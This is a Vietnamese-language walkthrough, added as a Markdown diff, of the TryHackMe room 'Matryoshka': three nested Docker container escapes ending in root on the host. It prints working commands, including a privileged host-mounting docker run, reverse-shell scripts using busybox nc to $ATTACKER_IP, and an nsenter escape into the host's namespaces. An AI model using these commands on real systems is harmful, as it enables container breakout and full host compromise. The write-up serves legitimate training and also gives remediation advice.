@@ -1,0 +1,126 @@
+---
+title: 'Matryoshka'
+description: 'Ba lớp Docker escape lồng nhau: một docker socket lộ khởi container privileged mount host, một thư mục inbox chia sẻ tự chạy script thả vào ở container sâu hơn, và một container --privileged --pid=host bị thoát ra bằng nsenter lên host EC2 thật.'
+date: 2026-06-27
+platform: tryhackme
+room: 'Matryoshka'
+roomUrl: 'https://tryhackme.com/room/matryoshka'
+difficulty: medium
+tags:
+  - 'docker'
+  - 'container-escape'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'privileged container escape'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Matryoshka" trên TryHackMe — các container escape lồng nhau, như búp bê Nga. SSH đưa ta vào bên trong một Docker container; một Docker socket lộ khởi một container privileged mount host; một thư mục_ _`inbox`_ _chia sẻ tự thực thi script thả vào ở một container sâu hơn; và cấu hình_ _`--privileged --pid=host`_ _của container đó cho phép_ _`nsenter`_ _thoát ra host thật._
+
+> Matryoshka là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Cả ba flag hiển thị dưới dạng `THM{<redacted>}` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+SSH với creds được cấp đổ vào bên trong **Docker container level1** (`/.dockerenv`) → **`docker`** **CLI và socket dùng được**, nên `docker run --privileged -v /:/host alpine chroot /host sh` cho **root trong một container mount host** (flag 2) → bên trong nó, một **`/mnt/level3share/inbox`** chia sẻ tự chạy script thả vào (kết quả ra `outbox`), thực thi chúng ở **level3** dưới root (flag 3) → `ps` cho thấy level3 chạy với **`--privileged --pid=host`**, nên PID 1 là init của host → `nsenter -t 1 -a` vào các namespace của host để có shell trên host **EC2** thật (host flag).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` chỉ thấy SSH. Credential được cấp đăng nhập vào một shell thông báo “Matryoshka Containment Unit” — và `/.dockerenv` cùng hostname container xác nhận ta đang trong Docker.
+
+```text
+ssh matryoshka@$IP   # -> container fbe9f684bbbc, uid=1000(matryoshka)
+```
+
+### **Lỗ hổng**
+
+Mỗi lớp là một primitive container-escape kinh điển xếp lên cái kế tiếp: một Docker socket tiếp cận được, một thư mục chia sẻ tự thực thi, và một container `--privileged --pid=host`. Đích là host, đạt tới từng con búp bê một.
+
+<Callout type="insight">
+
+Ba escape: (1) một **Docker socket** dùng được nghĩa là một container có thể khởi _một_ container khác mount filesystem của host (`-v /:/host`) — root tức thì ở lớp đó. (2) Một **thư mục chia sẻ mà một container đặc quyền hơn chạy script trong đó** là thực thi mã qua ranh giới. (3) **`--privileged --pid=host`** chia sẻ PID namespace của host, nên PID 1 là init của host — và `nsenter -t 1 -a` nhảy vào _toàn bộ_ namespace của init, tức lên chính host.
+
+</Callout>
+
+### **Bước 1 — Docker socket → container mount host (flag 2)**
+
+Bên trong level1, `docker` hoạt động. Khởi một container privileged mount host root và `chroot` vào:
+
+```text
+docker images   # alpine:3.20 available
+docker run -it --rm --privileged --pid=host --net=host -v /:/host alpine:3.20 chroot /host /bin/sh
+# whoami -> root ; cat /root/flag_level2.txt -> THM{<redacted>}
+```
+
+### **Bước 2 — inbox tự chạy → thực thi mã trong level3 (flag 3)**
+
+Lớp này có một `/mnt/level3share/` chia sẻ với `inbox`/`outbox`. Một runner thực thi bất kỳ script nào thả vào `inbox` và ghi kết quả ra `outbox`. Thả một script recon/reverse-shell:
+
+```text
+cat > /mnt/level3share/inbox/pwn.sh << 'EOF'
+#!/bin/sh
+busybox nc $ATTACKER_IP 4445 -e /bin/bash
+EOF
+# runs in level3 as root -> cat /root/flag_level3.txt -> THM{<redacted>}
+# (results also appear in /mnt/level3share/outbox/pwn.sh.out)
+```
+
+### **Bước 3 — nsenter vào host qua --pid=host (host flag)**
+
+Từ level3, `ps` tiết lộ nó được khởi thế nào:
+
+```text
+docker run --name level3 --privileged --pid=host ... matryoshka-level3:latest
+```
+
+`--pid=host` nghĩa là PID 1 bên trong level3 là **systemd của host**, và `--privileged` cấp `CAP_SYS_ADMIN`. Thả một script `nsenter` vào các namespace của PID 1 để đáp xuống host:
+
+```text
+cat > /mnt/level3share/inbox/pwn.sh << 'EOF'
+#!/bin/sh
+nsenter -t 1 -a -- sh -c 'busybox nc $ATTACKER_IP 4444 -e /bin/bash'
+EOF
+# nc -lvnp 4444 -> root shell on host 'matryoshka'
+# cat /root/flag_host.txt -> THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.3** (`AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H`). Một user container quyền thấp thoát ba lớp Docker lồng nhau: một Docker socket tiếp cận được cho một container privileged mount host, một thư mục chia sẻ tự thực thi cho thực thi mã ở container sâu hơn, và một container `--privileged --pid=host` bị thoát bằng `nsenter` lên root đầy đủ trên host nền — xâm phạm hoàn toàn host và mọi container trên nó.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ phơi bày Docker socket** (`/var/run/docker.sock`) bên trong container — nó tương đương host root.
+- **Không chạy container** **`--privileged`** **hay** **`--pid=host`** trừ khi thực sự cần; drop capabilities và dùng user namespaces.
+- **Không tự thực thi file từ một thư mục chia sẻ, ghi được** trong một ngữ cảnh đặc quyền hơn — đó là RCE qua ranh giới. Xác minh và sandbox mọi job runner.
+- **Phân đoạn các lớp.** Một container không bao giờ được tiếp cận namespace init của host.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một Docker socket là host root.** Nếu một container nói chuyện được với `docker`, nó mount được `/` của host.
+- **Thư mục chia sẻ tự chạy là RCE.** Script được một runner đặc quyền thực thi vượt ranh giới tin cậy.
+- **`--privileged --pid=host`** **=** **`nsenter -t 1 -a`\*\***.\*\* PID 1 là init của host; vào namespace của nó là một host shell.
+- **Escape lồng nhau.** Cấu hình sai của mỗi lớp là bàn đạp của lớp kế tiếp.
+
+Matryoshka là một box an ninh container tập trung, nơi mỗi con búp bê là một Docker escape đời thực. Cảm ơn đã đọc.
